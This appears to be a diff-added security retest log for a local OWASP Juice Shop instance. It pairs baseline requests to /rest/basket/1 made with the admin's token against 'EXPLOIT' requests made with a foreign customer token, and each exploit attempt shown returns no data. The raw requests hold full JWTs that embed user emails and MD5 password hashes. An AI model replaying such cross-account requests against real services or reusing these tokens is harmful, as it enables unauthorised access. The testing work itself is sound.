+{"status":"success","data":{"id":2,"coupon":null,"UserId":2,"createdAt":"2026-11-29T12:03:45.161Z","updatedAt":"2026-11-29T12:03:45.161Z","Products":[{"id":4,"name":"Raspberry Juice (1000ml)","description":"Made from blended Raspberry Pi, water and sugar.","price":4.99,"deluxePrice":4.99,"image":"raspberry_juice.jpg","alternateImages":[{"file":"raspberry_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"raspberry_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"raspberry_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T12:03:44.533Z","updatedAt":"2026-11-29T12:03:44.533Z","deletedAt":null,"BasketItem":{"ProductId":4,"BasketId":2,"id":4,"quantity":2,"createdAt":"2026-11-29T12:03:45.319Z","updatedAt":"2026-11-29T12:03:45.319Z"}}]}}
+==================================================================
+F3 | BASELINE  GET /rest/basket/1   (owner token: admin@juice-sh.op)
+timestamp: 2026-11-29T17:18:10Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NzI2OTB9.NaCB2V0RnuoyZMKz_od1ttL5SHuX2MS5f1t2zk0SAJxrMvDTNHaSzK0kvE0aQDpnGpK2U-ergGBHJoxDSHi15ANEC95OIttDW-EAqXRI3HEtw27qOM8SC9sOoIO-ADOlrhk-WPFgFyeltUjAvqdqRQDsbxXps_nzMHWAG_RcpQ4
+
+
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 1994
+ETag: W/"7ca-d9dzaUU6I8A3cQevAWi2jFrG3LY"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:18:10 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":{"id":1,"coupon":null,"UserId":1,"createdAt":"2026-11-29T16:24:21.327Z","updatedAt":"2026-11-29T16:24:21.327Z","Products":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":2,"name":"Orange Juice (1000ml)","description":"Made from oranges hand-picked by Uncle Dittmeyer.","price":2.99,"deluxePrice":2.49,"image":"orange_juice.jpg","alternateImages":[{"file":"orange_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"orange_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"orange_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":2,"BasketId":1,"id":2,"quantity":3,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":3,"name":"Eggfruit Juice (500ml)","description":"Now with even more exotic flavour.","price":8.99,"deluxePrice":8.99,"image":"eggfruit_juice.jpg","alternateImages":[{"file":"eggfruit_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"eggfruit_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"eggfruit_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":3,"BasketId":1,"id":3,"quantity":1,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}}]}}
+
+==================================================================
+F3 | EXPLOIT   GET /rest/basket/1   (foreign token: f3-1795972690-3477618.example@quarantine.test)
+timestamp: 2026-11-29T17:18:10Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjo0MiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImYzLTE3OTU5NzI2OTAtMzQ3NzYxOC5leGFtcGxlQHF1YXJhbnRpbmUudGVzdCIsInBhc3N3b3JkIjoiYzg4YTY5OTg4Njc3MDhlNjUzYjc2OGQ0YjQ1ZjVkNjkiLCJyb2xlIjoiY3VzdG9tZXIiLCJkZWx1eGVUb2tlbiI6IiIsImxhc3RMb2dpbklwIjoiMC4wLjAuMCIsInByb2ZpbGVJbWFnZSI6Ii9hc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHQuc3ZnIiwidG90cFNlY3JldCI6IiIsImlzQWN0aXZlIjp0cnVlLCJjcmVhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjE4OjEwLjM1MyArMDA6MDAiLCJ1cGRhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjE4OjEwLjM1MyArMDA6MDAiLCJkZWxldGVkQXQiOm51bGx9LCJiaWQiOjIyLCJpYXQiOjE3OTU5NzI2OTB9.xgxjBZRD-_dhANbvMTB3jPLjmsHEkHrbEjHIap8BfcMaK9caTOfO4DdyaA5q_8rKgN_bg5E4E66Q0DlOXU5vQxAT1_eTkET6tqFcyVArsAFeqqosvvqviUwuQTRQUvmdbC9MrCEfqYbFYEe183Rqr4B_qdVdjdj6FYxUSPnvfbk
+
+
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 32
+ETag: W/"20-bff5r/a5MyNNWy9hjn8a8pOLDxA"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:18:10 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":null}
+
+==================================================================
+F3 | BASELINE  GET /rest/basket/1   (owner token: admin@juice-sh.op)
+timestamp: 2026-11-29T17:19:39Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+--- RAW REQUEST ---
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NzI3Nzl9.ouSx2H-NLq9hTj-mod7K3f6gSr0XuuZCHFU2_rql3Yo3_zNNk1fypfCIKdg1S5Up_xlW6hVHo14bnJyRAVaFjvfjyniUtbUK0yxkLctMrvA6XjjhxIZ1tCeYjq_Ghr_hxFW87Jo4r6XK9BylnlK3vxiNnHWFxaIlyXuo-dSG0TM
+
+
+--- RAW RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 1994
+ETag: W/"7ca-d9dzaUU6I8A3cQevAWi2jFrG3LY"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:19:39 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":{"id":1,"coupon":null,"UserId":1,"createdAt":"2026-11-29T16:24:21.327Z","updatedAt":"2026-11-29T16:24:21.327Z","Products":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":2,"name":"Orange Juice (1000ml)","description":"Made from oranges hand-picked by Uncle Dittmeyer.","price":2.99,"deluxePrice":2.49,"image":"orange_juice.jpg","alternateImages":[{"file":"orange_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"orange_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"orange_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":2,"BasketId":1,"id":2,"quantity":3,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":3,"name":"Eggfruit Juice (500ml)","description":"Now with even more exotic flavour.","price":8.99,"deluxePrice":8.99,"image":"eggfruit_juice.jpg","alternateImages":[{"file":"eggfruit_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"eggfruit_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"eggfruit_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":3,"BasketId":1,"id":3,"quantity":1,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}}]}}
+
+==================================================================
+F3 | EXPLOIT   GET /rest/basket/1   (foreign token: f3-1795972779-3480816.example@quarantine.test)
+timestamp: 2026-11-29T17:19:39Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+--- RAW REQUEST ---
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjo0MywidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImYzLTE3OTU5NzI3NzktMzQ4MDgxNi5leGFtcGxlQHF1YXJhbnRpbmUudGVzdCIsInBhc3N3b3JkIjoiYzg4YTY5OTg4Njc3MDhlNjUzYjc2OGQ0YjQ1ZjVkNjkiLCJyb2xlIjoiY3VzdG9tZXIiLCJkZWx1eGVUb2tlbiI6IiIsImxhc3RMb2dpbklwIjoiMC4wLjAuMCIsInByb2ZpbGVJbWFnZSI6Ii9hc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHQuc3ZnIiwidG90cFNlY3JldCI6IiIsImlzQWN0aXZlIjp0cnVlLCJjcmVhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjE5OjM5LjA2OCArMDA6MDAiLCJ1cGRhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjE5OjM5LjA2OCArMDA6MDAiLCJkZWxldGVkQXQiOm51bGx9LCJiaWQiOjIzLCJpYXQiOjE3OTU5NzI3Nzl9.GUhAwY1UIbRe5dFvkDv0U7ArAyphth0o9t8DLngsOQcykxTQr8A1lEq1QzerL0Zy6WtGZzeCmWvfc1tPALKB5hxak-DCDsCrJeX18m1vSMF4JXVWteMUa46qOXEYXvRTqrV8Qjq-Udecb2tF5_ReLTNcH3yf4ntpCHp408Q2FuQ
+
+
+--- RAW RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 32
+ETag: W/"20-bff5r/a5MyNNWy9hjn8a8pOLDxA"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:19:39 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":null}
+
+==================================================================
+F3 | BASELINE  GET /rest/basket/1   (owner token: admin@juice-sh.op)
+timestamp: 2026-11-29T17:20:00Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+--- RAW REQUEST ---
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NzI4MDF9.Ng-sM51lfjT2i-5H9MYBK8rXRJp4uqMbDJP7fDPf6gL88HnK9waFAtJFEHjqWks4Jt9wgArEfjTlsAltjOKTjvESIC3vPa_Za7ylGJkQ5PNE6pXi2slOuHBoLviQF0Xf6vdEqq8_fBtAM0u-liBOoB9ISVLNbBDyeCjSVRud9uQ
+
+
+--- RAW RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 1994
+ETag: W/"7ca-d9dzaUU6I8A3cQevAWi2jFrG3LY"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:20:00 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":{"id":1,"coupon":null,"UserId":1,"createdAt":"2026-11-29T16:24:21.327Z","updatedAt":"2026-11-29T16:24:21.327Z","Products":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":2,"name":"Orange Juice (1000ml)","description":"Made from oranges hand-picked by Uncle Dittmeyer.","price":2.99,"deluxePrice":2.49,"image":"orange_juice.jpg","alternateImages":[{"file":"orange_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"orange_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"orange_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":2,"BasketId":1,"id":2,"quantity":3,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":3,"name":"Eggfruit Juice (500ml)","description":"Now with even more exotic flavour.","price":8.99,"deluxePrice":8.99,"image":"eggfruit_juice.jpg","alternateImages":[{"file":"eggfruit_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"eggfruit_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"eggfruit_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":3,"BasketId":1,"id":3,"quantity":1,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}}]}}
+
+==================================================================
+F3 | EXPLOIT   GET /rest/basket/1   (foreign token: f3-1795972800-3481425.example@quarantine.test)
+timestamp: 2026-11-29T17:20:00Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+--- RAW REQUEST ---
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjo0NCwidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImYzLTE3OTU5NzI4MDAtMzQ4MTQyNS5leGFtcGxlQHF1YXJhbnRpbmUudGVzdCIsInBhc3N3b3JkIjoiYzg4YTY5OTg4Njc3MDhlNjUzYjc2OGQ0YjQ1ZjVkNjkiLCJyb2xlIjoiY3VzdG9tZXIiLCJkZWx1eGVUb2tlbiI6IiIsImxhc3RMb2dpbklwIjoiMC4wLjAuMCIsInByb2ZpbGVJbWFnZSI6Ii9hc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHQuc3ZnIiwidG90cFNlY3JldCI6IiIsImlzQWN0aXZlIjp0cnVlLCJjcmVhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjIwOjAwLjQ5NyArMDA6MDAiLCJ1cGRhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjIwOjAwLjQ5NyArMDA6MDAiLCJkZWxldGVkQXQiOm51bGx9LCJiaWQiOjI0LCJpYXQiOjE3OTU5NzI4MDF9.ciegBgeYSx1a5EqXkwjpRyWP80pjjpKvZe79KJfLWRP8gLbIeQWKt787fmHGjHHL2zVgCu6GhkPHz6NKz0zUAxf8RaRUYY2BEc5UYhQkikKbjdjcRCOMHMnyfIWmJpW-NHc1AnzmMJoQFYNTNU9dfRKe6nvTithSKYaLgStfIug
+
+
+--- RAW RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 32
+ETag: W/"20-bff5r/a5MyNNWy9hjn8a8pOLDxA"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:20:00 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":null}
+
+==================================================================
+F3 | BASELINE  GET /rest/basket/1   (owner token: admin@juice-sh.op)
+timestamp: 2026-11-29T17:21:57Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+--- RAW REQUEST ---
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOSAxNjoyNDoxOS42OTAgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU5NzI5MTd9.fFjR93u2uNk0JiyAGnzKQagWbTMlUS23jSt3poFxDGuHyFDjThXQbC9XDL6J_pwqvE9rvS9SV58Lou1OUqI39MdTwG47kx0ARiTVsExE55299EtrsXLwBGL1Z5keJRehkncE_Q9q4qDE_M52AABYidXNxTiidJQNVqim_cqcnFU
+
+
+--- RAW RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 1994
+ETag: W/"7ca-d9dzaUU6I8A3cQevAWi2jFrG3LY"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:21:57 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":{"id":1,"coupon":null,"UserId":1,"createdAt":"2026-11-29T16:24:21.327Z","updatedAt":"2026-11-29T16:24:21.327Z","Products":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":2,"name":"Orange Juice (1000ml)","description":"Made from oranges hand-picked by Uncle Dittmeyer.","price":2.99,"deluxePrice":2.49,"image":"orange_juice.jpg","alternateImages":[{"file":"orange_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"orange_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"orange_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":2,"BasketId":1,"id":2,"quantity":3,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}},{"id":3,"name":"Eggfruit Juice (500ml)","description":"Now with even more exotic flavour.","price":8.99,"deluxePrice":8.99,"image":"eggfruit_juice.jpg","alternateImages":[{"file":"eggfruit_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"eggfruit_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"eggfruit_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-29T16:24:20.695Z","updatedAt":"2026-11-29T16:24:20.695Z","deletedAt":null,"BasketItem":{"ProductId":3,"BasketId":1,"id":3,"quantity":1,"createdAt":"2026-11-29T16:24:21.486Z","updatedAt":"2026-11-29T16:24:21.486Z"}}]}}
+
+==================================================================
+F3 | EXPLOIT   GET /rest/basket/1   (foreign token: f3-1795972916-3486323.example@quarantine.test)
+timestamp: 2026-11-29T17:21:57Z
+assessed build SHA: bbcf269708853b5b0456566e66f812e9104117cc
+request URI: http://127.0.0.1:3000/rest/basket/1
+==================================================================
+--- RAW REQUEST ---
+GET /rest/basket/1 HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjo0NSwidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImYzLTE3OTU5NzI5MTYtMzQ4NjMyMy5leGFtcGxlQHF1YXJhbnRpbmUudGVzdCIsInBhc3N3b3JkIjoiYzg4YTY5OTg4Njc3MDhlNjUzYjc2OGQ0YjQ1ZjVkNjkiLCJyb2xlIjoiY3VzdG9tZXIiLCJkZWx1eGVUb2tlbiI6IiIsImxhc3RMb2dpbklwIjoiMC4wLjAuMCIsInByb2ZpbGVJbWFnZSI6Ii9hc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHQuc3ZnIiwidG90cFNlY3JldCI6IiIsImlzQWN0aXZlIjp0cnVlLCJjcmVhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjIxOjU2Ljk1NiArMDA6MDAiLCJ1cGRhdGVkQXQiOiIyMDI2LTExLTI5IDE3OjIxOjU2Ljk1NiArMDA6MDAiLCJkZWxldGVkQXQiOm51bGx9LCJiaWQiOjI1LCJpYXQiOjE3OTU5NzI5MTd9.oA-wLfdc-N7Ll1ydRlQ-iyFFdZK2vjuvcM-kaK0DTcIFfH4eDxeOuhf-1PrUzgyAxwWjcSfxo7zWKV1_AvjIZRSMahvr-FbRS4cPVHX9rrXjhenarcq2I2tnsHtb0ud2w1ie3Sm2dci33N2E3gurYEFpL0zVyLhQ6HjKAZgSWso
+
+
+--- RAW RESPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 32
+ETag: W/"20-bff5r/a5MyNNWy9hjn8a8pOLDxA"
+Vary: Accept-Encoding
+Date: Sun, 29 Nov 2026 17:21:57 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+
+-- body --
+{"status":"success","data":null}
+
